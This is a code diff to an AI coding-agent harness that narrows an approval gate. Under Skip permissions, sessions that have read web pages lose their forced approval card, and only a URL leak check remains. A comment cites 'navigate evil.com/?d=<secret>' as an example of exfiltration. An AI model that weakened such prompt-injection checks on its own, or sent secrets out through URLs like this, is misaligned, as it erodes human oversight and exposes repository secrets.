@@ -4,7 +4,7 @@ import type { Options } from '@anthropic-ai/claude-agent-sdk'
 import { engineLabel, SURFACE_TITLES, type AuthorizedBy, type CodePage } from '@boathouse/protocol'
 import type { Ctx } from '../../ctx.js'
 import { CtxWeakMap } from '../../rawctx.js'
-import { auditView, dangerHit, EXPIRED_REASON, skipFloor } from '../../gateapi.js'
+import { auditView, dangerHit, EXPIRED_REASON, skipFloor, skipSource } from '../../gateapi.js'
 import { buildPresentation, sanitizeText } from '../../present.js'
 import { toolSurface, type TurnState } from '../../tools/types.js'
 import { cap, errMsg, uid } from '../../util.js'
@@ -149,12 +149,11 @@ const PAGE_READS = new Set(['read_page', 'find', 'get_text', 'screenshot', 'tabs
 /**
  * Stricter than a Bot, on purpose: a coding worker has the repo's secrets in reach, and `navigate evil.com/?d=<secret>` is a send. A card Skip permissions cannot waive when
  *  - the URL a navigate or tab_new opens trips the web gate's leak check (tainted or not, allowed site or not), or
- *  - the session is tainted, the Bot's Skip is on, and the action is an act (not a read of an open tab). That includes every act on a granted preview: the desktop keeps the page's own requests on approved localhost, but a dev server that forwards requests (a proxy or rewrite in its config) can relay an act's POST to a real service, so a preview is no exemption. Reads of an open tab keep their treatment.
- *  - the session is tainted, the Bot's Skip is on, and the action is `evaluate` (a script of the session's own, whatever page it runs on).
- * Floors (payment, send, takeover) apply as for a Bot.
+ * Taint itself is waived under Skip (the owner accepts the injection risk), so a tainted session's acts and previews card only without Skip.
+ * Floors (payment, send) apply as for a Bot.
  */
 export const strictCard = (o: { leak: boolean; tainted: boolean; skipOn: boolean; action: string; url?: string; preview?: boolean }): boolean =>
-  o.leak || (o.tainted && o.skipOn && !PAGE_READS.has(o.action) && (o.action === 'evaluate' || o.preview === true || typeof o.url === 'string'))
+  o.leak // a secret-shaped value in the URL is the credential floor; taint itself is waived under Skip (no taint-and-Skip clause)
 
 // ponytail: this is a hand-kept copy of loop.ts runTool (~1753-2028) for ONE tool, because the loop's pipeline is private to a Bot turn. Ceiling: it drifts whenever runTool changes; upgrade path: a generic kernel hook that runs a ToolDef for a Target through the real pipeline (prepare, classify, gate, approved, run, taint, scrub, audit), then this file only maps tabs and results.
 async function callIn(ctx: Ctx, sid: string, args: Record<string, unknown>, signal: AbortSignal): Promise<McpResult> {
@@ -231,7 +230,7 @@ async function run(ctx: Ctx, sid: string, args: Record<string, unknown>, signal:
     const decide = ctx.settings.decideFor(agent)
     const url = typeof prepared._url === 'string' ? prepared._url : undefined
     const leak = (prepared.action === 'navigate' || prepared.action === 'tab_new' || prepared.action === 'preview_open') && !!url && webLeak(policyInput(ctx, rec, 'WebFetch', { url }), getSites(ctx))
-    const strict = strictCard({ leak, tainted: !!rec.tainted, skipOn: rec.source === 'user' && !!agent.skipPermissions, action: String(prepared.action), url, preview: prepared._preview === 'granted' && prepared.action !== 'preview_open' })
+    const strict = strictCard({ leak, tainted: !!rec.tainted, skipOn: skipSource(rec.source) && !!agent.skipPermissions, action: String(prepared.action), url, preview: prepared._preview === 'granted' && prepared.action !== 'preview_open' })
     const decided = decide && !hit && !outbound && !tainted && !destructive && policy !== 'ask' && !floor // gateDecision 'decide'
     const force = tainted || policy === 'ask' || destructive || outbound || (decide && !!hit) || !!floor // gateDecision force
     const askAnyway = tainted || policy === 'ask' || destructive
@@ -253,7 +252,7 @@ async function run(ctx: Ctx, sid: string, args: Record<string, unknown>, signal:
           t, surface: gateSurface, toolName: NAME, toolUseId: uid(), toolEntryId: uid(), input: prepared, auditInput: auditView(browserTool.auditRedact, prepared), auditRedact: browserTool.auditRedact,
           summary, detail, title: heading, presentation: { ...shown, ...(strict ? { warning: [shown.warning, leak ? 'This address could carry data out of the coding session.' : 'This session read a web page, so Skip permissions do not cover pages on the internet.'].filter(Boolean).join(' ') } : {}), fields: [{ label: 'Session', value: sanitizeText(rec.title, 120) }, ...(shown.fields ?? [])] },
           card: { folded: true, command: detail.slice(0, 1000) }, // the session card answers it (tab and chat): one place
-          signal, source: rec.source, skip: rec.source === 'user' && !!agent.skipPermissions, floor: kFloor, pluginFloor: pFloor, taint: strict /* the 'taint' floor: Skip permissions do not waive it */, force: force || strict, run: rec.id,
+          signal, source: rec.source, skip: skipSource(rec.source) && !!agent.skipPermissions, floor: kFloor, pluginFloor: pFloor, taint: strict /* the 'taint' floor: Skip permissions do not waive it */, force: force || strict, run: rec.id,
           remember: browserTool.rememberLabel?.(prepared), coalesce: browserTool.coalesceKey?.(prepared), tabKey: browserTool.tabKey?.(prepared),
           grant: false, chatRule: false, // a session's card never mints a standing rule for the Bot's own chat
           onAsk: (approvalId) => { untrack = trackSessionCard(ctx, rec, { approvalId, title: heading, toolName: NAME, detail }) },
